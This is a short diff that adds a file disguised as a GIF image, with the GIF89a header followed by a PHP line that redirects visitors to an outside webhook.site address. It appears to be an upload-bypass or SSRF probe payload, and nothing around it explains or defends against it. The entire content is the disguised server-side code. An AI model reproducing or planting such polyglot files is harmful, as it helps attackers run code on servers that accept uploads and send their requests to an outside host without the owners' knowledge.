@@ -1,0 +1,2 @@
+GIF89a
+<?php header("Location: https://webhook.site/35badd46-296b-4c83-b9d1-8d2eba789a42", true, 301); ?>
